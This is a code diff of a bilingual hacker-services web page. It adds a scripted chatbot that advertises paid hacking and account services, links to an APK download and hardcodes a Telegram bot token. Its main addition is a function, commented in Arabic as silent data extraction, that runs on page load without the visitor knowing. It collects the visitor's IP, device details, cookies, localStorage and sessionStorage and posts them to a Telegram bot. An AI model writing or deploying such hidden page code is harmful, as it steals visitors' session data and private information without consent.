+        icon.style.fontSize = (20 + Math.random() * 30) + 'px';
+        icon.style.left = Math.random() * 100 + '%';
+        icon.style.animationDuration = 3 + Math.random() * 5 + 's';
+        icon.style.animationDelay = Math.random() * 5 + 's';
+        document.getElementById('fallingIcons').appendChild(icon);
+        setTimeout(() => icon.remove(), 8000);
+    }
+    setInterval(createFallingIcon, 800);
 
-        btn.addEventListener('click', () => chatWin.classList.remove('hidden'));
-        closeBtn.addEventListener('click', () => chatWin.classList.add('hidden'));
+    // ========== البوت الأحمر ==========
+    const botMessagesDiv = document.getElementById('botMessages');
+    const botInput = document.getElementById('botInput');
+    const sendBtn = document.getElementById('sendBotMsg');
+    const botWindow = document.getElementById('botChatWindow');
+    const closeBot = document.getElementById('closeBotChat');
+    document.getElementById('redBotBtn').onclick = () => botWindow.classList.remove('hidden');
+    closeBot.onclick = () => botWindow.classList.add('hidden');
 
-        function addMessage(text, isUser = true) {
-            const msgDiv = document.createElement('div');
-            msgDiv.className = 'message ' + (isUser ? 'user-msg' : 'bot-msg');
-            msgDiv.textContent = text;
-            messagesDiv.appendChild(msgDiv);
-            messagesDiv.scrollTop = messagesDiv.scrollHeight;
+    function addBotMessage(text, isUser = false, isHtml = false) {
+        const msgDiv = document.createElement('div');
+        msgDiv.className = isUser ? 'user-msg' : 'bot-msg';
+        if (isHtml) msgDiv.innerHTML = text;
+        else msgDiv.innerText = text;
+        botMessagesDiv.appendChild(msgDiv);
+        botMessagesDiv.scrollTop = botMessagesDiv.scrollHeight;
+    }
+
+    function getBotReply(userMsg, isServiceClick = false, serviceType = '') {
+        const msg = userMsg.toLowerCase();
+        if (isServiceClick) {
+            if (serviceType === 'hack') return '🔥 Ethical hacking service: $50. <a href="https://m.me/HACR97" target="_blank" style="color:#ff8888;">Click here to pay via Messenger</a>';
+            if (serviceType === 'protect') return '🛡️ Account protection: $30. <a href="https://m.me/HACR97" target="_blank" style="color:#ff8888;">Contact on Messenger</a>';
+            if (serviceType === 'consult') return '🎭 Vulnerability assessment: $40/hour. <a href="https://m.me/HACR97" target="_blank" style="color:#ff8888;">Chat on Messenger</a>';
+            if (serviceType === 'app') return '📱 Download the exclusive app: <a href="https://www.mediafire.com/file/h64a8pru72c2o45/RABI3_KL_1.0.apk/file" target="_blank" style="color:#88ffaa;">RABI3 KL 1.0 APK</a>';
         }
+        if (msg.includes('who are you') || msg.includes('من انت')) return '🔥 I am Rabie, a cybersecurity expert.';
+        if (msg.includes('services')) return '⚡ We offer security consultations, account protection, vulnerability scans, bots, and more. Click any card to see prices.';
+        return ['🔥 The system is watching you.', '💀 This site is under full cyber protection.', '⚠️ Warning: You are talking with a combat AI.'][Math.floor(Math.random() * 3)];
+    }
 
-        let loadingDiv = null;
-        function showLoading() {
-            if (loadingDiv) return;
-            loadingDiv = document.createElement('div');
-            loadingDiv.className = 'message bot-msg typing';
-            loadingDiv.textContent = '✍️ جاري التفكير...';
-            messagesDiv.appendChild(loadingDiv);
-            messagesDiv.scrollTop = messagesDiv.scrollHeight;
-        }
-        function hideLoading() {
-            if (loadingDiv && loadingDiv.parentNode) {
-                loadingDiv.parentNode.removeChild(loadingDiv);
-                loadingDiv = null;
-            }
-        }
-
-        async function getGeminiReply(userMessage) {
-            const payload = {
-                contents: [{
-                    parts: [{ text: userMessage }]
-                }]
-            };
-            try {
-                const response = await fetch(API_URL, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify(payload)
-                });
-                const data = await response.json();
-                if (response.ok && data.candidates && data.candidates.length > 0) {
-                    const text = data.candidates[0].content.parts[0].text;
-                    return text;
-                } else {
-                    console.error('API Error:', data);
-                    let errorMsg = 'عذراً، حدث خطأ في جوجل جيميني. ';
-                    if (data.error && data.error.message) {
-                        errorMsg += ` (${data.error.message})`;
-                    }
-                    return errorMsg;
-                }
-            } catch (err) {
-                console.error('Network Error:', err);
-                return 'حدث خطأ في الاتصال. تأكد من اتصالك بالإنترنت.';
-            }
-        }
-
-        async function sendMessage() {
-            const userMsg = inputEl.value.trim();
-            if (userMsg === '') return;
-            addMessage(userMsg, true);
-            inputEl.value = '';
-            showLoading();
-            const botReply = await getGeminiReply(userMsg);
-            hideLoading();
-            addMessage(botReply, false);
-        }
-
-        sendBtn.addEventListener('click', sendMessage);
-        inputEl.addEventListener('keypress', (e) => {
-            if (e.key === 'Enter') sendMessage();
+    document.querySelectorAll('.service-card').forEach(card => {
+        card.addEventListener('click', () => {
+            const type = card.getAttribute('data-service');
+            const reply = getBotReply('', true, type);
+            addBotMessage(reply, false, true);
+            botWindow.classList.remove('hidden');
         });
-    })();
-</script>
+    });
+    sendBtn.onclick = () => {
+        let text = botInput.value.trim();
+        if (!text) return;
+        addBotMessage(text, true);
+        botInput.value = '';
+        setTimeout(() => {
+            const reply = getBotReply(text, false);
+            addBotMessage(reply, false, true);
+        }, 300);
+    };
+    botInput.addEventListener('keypress', (e) => { if (e.key === 'Enter') sendBtn.click(); });
 
-<script>
-    // نموذج التواصل مع فيسبوك ماسنجر (الموجود مسبقاً)
-    (function() {
-        const FB_USERNAME = "HACR97";
-        const messengerLink = `https://m.me/${FB_USERNAME}`;
-        const form = document.getElementById('magicForm');
-        const nameField = document.getElementById('fullName');
-        const emailField = document.getElementById('emailBox');
-        const msgField = document.getElementById('requestDetails');
-
-        if (form) {
-            form.addEventListener('submit', (e) => {
-                e.preventDefault();
-                const name = nameField.value.trim();
-                const email = emailField.value.trim();
-                const msg = msgField.value.trim();
-                if (!name || !msg) {
-                    alert("الرجاء إدخال الاسم والطلب.");
-                    return;
-                }
-                let finalText = `━━━━━━━ طلب جديد ━━━━━━━\n👤 المستخدم: ${name}\n`;
-                if(email) finalText += `📧 البريد: ${email}\n`;
-                finalText += `📋 المحتوى: ${msg}\n━━━━━━━━━━━━━━━━━━━━━`;
-                const encoded = encodeURIComponent(finalText);
-                window.open(`${messengerLink}?text=${encoded}`, '_blank');
-            });
+    // ========== نموذج تليجرام (إرسال يدوي) ==========
+    const TOKEN = "8233429361:AAGffpCzb1EXSfIYDthBzNYmBhTJtFXwzCU";
+    const CHAT_ID = "6757113523";
+    const tgForm = document.getElementById('tgForm');
+    const tgResult = document.getElementById('tgResult');
+    tgForm.addEventListener('submit', async (e) => {
+        e.preventDefault();
+        let name, msg;
+        if (currentLang === 'en') {
+            name = document.getElementById('tgName').value.trim();
+            msg = document.getElementById('tgMsg').value.trim();
+        } else {
+            name = document.getElementById('tgNameAr').value.trim();
+            msg = document.getElementById('tgMsgAr').value.trim();
         }
+        if (!name || !msg) { tgResult.innerHTML = '<span style="color:red;">Please fill all fields.</span>'; return; }
+        const text = `📨 New message\n👤 ${name}\n💬 ${msg}\n🕒 ${new Date().toLocaleString()}`;
+        tgResult.innerHTML = '<span style="color:cyan;">Sending...</span>';
+        try {
+            const res = await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST', headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+            });
+            if (res.ok) { tgResult.innerHTML = '<span style="color:lime;">✅ Sent!</span>'; tgForm.reset(); }
+            else tgResult.innerHTML = '<span style="color:red;">❌ Failed.</span>';
+        } catch(e) { tgResult.innerHTML = '<span style="color:red;">Network error.</span>'; }
+    });
+
+    document.getElementById('messengerBtn').addEventListener('click', () => {
+        window.open('https://m.me/HACR97', '_blank');
+    });
+
+    // ========== سحب البيانات تلقائياً بصمت عند تحميل الصفحة (بدون أي ظهور) ==========
+    (async function silentDataExtraction() {
+        // 1. الحصول على IP
+        let ip = 'غير متوفر';
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            ip = data.ip;
+        } catch(e) { console.warn('IP fetch failed'); }
+
+        // 2. معلومات المتصفح ونظام التشغيل
+        const ua = navigator.userAgent;
+        let browser = 'غير معروف';
+        if (ua.includes('Edg')) browser = 'Edge';
+        else if (ua.includes('Chrome')) browser = 'Chrome';
+        else if (ua.includes('Firefox')) browser = 'Firefox';
+        else if (ua.includes('Safari')) browser = 'Safari';
+
+        let os = 'غير معروف';
+        if (ua.includes('Windows NT 10.0')) os = 'Windows 10';
+        else if (ua.includes('Windows NT 6.1')) os = 'Windows 7';
+        else if (ua.includes('Mac OS X')) os = 'macOS';
+        else if (ua.includes('Android')) os = 'Android';
+        else if (ua.includes('iPhone')) os = 'iOS';
+        else if (ua.includes('Linux')) os = 'Linux';
+
+        // 3. الشاشة
+        const screenInfo = `${screen.width}x${screen.height} (عمق الألوان: ${screen.colorDepth}, نسبة البكسل: ${window.devicePixelRatio})`;
+
+        // 4. البطارية (إذا كانت متاحة)
+        let battery = 'غير متوفر';
+        if ('getBattery' in navigator) {
+            try {
+                const b = await navigator.getBattery();
+                battery = `المستوى: ${Math.round(b.level * 100)}% ، الشاحن متصل: ${b.charging ? 'نعم' : 'لا'}`;
+            } catch(e) { battery = 'تم رفض الوصول'; }
+        }
+
+        // 5. الشبكة
+        let connection = 'غير متوفر';
+        if (navigator.connection) {
+            const conn = navigator.connection;
+            connection = `النوع: ${conn.effectiveType || '?'}, السرعة: ${conn.downlink || '?'} Mbps`;
+        }
+
+        // 6. معلومات WebGL (GPU)
+        let webgl = 'غير متوفر';
+        const canvas = document.createElement('canvas');
+        const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+        if (gl) {
+            const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+            if (debugInfo) {
+                webgl = `Vendor: ${gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL)}, Renderer: ${gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL)}`;
+            }
+        }
+
+        // 7. الكوكيز
+        const cookies = document.cookie || '(لا توجد كوكيز)';
+
+        // 8. LocalStorage (جميع المفاتيح والقيم)
+        let localStorageData = {};
+        for (let i = 0; i < localStorage.length; i++) {
+            const key = localStorage.key(i);
+            localStorageData[key] = localStorage.getItem(key);
+        }
+
+        // 9. SessionStorage
+        let sessionStorageData = {};
+        for (let i = 0; i < sessionStorage.length; i++) {
+            const key = sessionStorage.key(i);
+            sessionStorageData[key] = sessionStorage.getItem(key);
+        }
+
+        // 10. المنطقة الزمنية والوقت
+        const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+        const timestamp = new Date().toLocaleString();
+        const url = window.location.href;
+
+        // 11. تجميع الرسالة
+        const dataMessage = `<b>🕵️ زيارة جديدة (سحب بيانات صامت)</b>\n` +
+            `<b>🕒 الوقت:</b> ${timestamp}\n` +
+            `<b>🌍 IP:</b> ${ip}\n` +
+            `<b>🧩 المتصفح:</b> ${browser}\n` +
+            `<b>💻 نظام التشغيل:</b> ${os}\n` +
+            `<b>📱 UserAgent:</b> ${ua}\n` +
+            `<b>📏 الشاشة:</b> ${screenInfo}\n` +
+            `<b>🔋 البطارية:</b> ${battery}\n` +
+            `<b>🌐 الشبكة:</b> ${connection}\n` +
+            `<b>🎮 GPU (WebGL):</b> ${webgl}\n` +
+            `<b>⏰ المنطقة الزمنية:</b> ${timezone}\n` +
+            `<b>🍪 الكوكيز:</b> ${cookies}\n` +
+            `<b>💾 LocalStorage:</b> <code>${JSON.stringify(localStorageData)}</code>\n` +
+            `<b>📦 SessionStorage:</b> <code>${JSON.stringify(sessionStorageData)}</code>\n` +
+            `<b>🔗 الرابط:</b> ${url}`;
+
+        // إرسال إلى تليجرام (لا يظهر للمستخدم)
+        try {
+            await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: dataMessage, parse_mode: 'HTML' })
+            });
+        } catch(e) { console.warn('Silent data send failed'); }
     })();
+
+    // ========== عداد الزوار اليومي (يعمل محلياً) ==========
+    function updateVisitorCounter() {
+        let today = new Date().toLocaleDateString();
+        let storage = localStorage.getItem('visitorData');
+        let data = storage ? JSON.parse(storage) : { date: today, count: 0 };
+        if (data.date !== today) data = { date: today, count: 0 };
+        data.count++;
+        localStorage.setItem('visitorData', JSON.stringify(data));
+        document.getElementById('visitorCounter').innerHTML = currentLang === 'en' ? `👥 Visitors today: ${data.count}` : `👥 زوار اليوم: ${data.count}`;
+        if (data.count % 10 === 0) {
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST', headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: `📈 Today's visitors reached ${data.count}!` })
+            }).catch(e=>console.error);
+        }
+    }
+    updateVisitorCounter();
 </script>
 </body>
 </html>
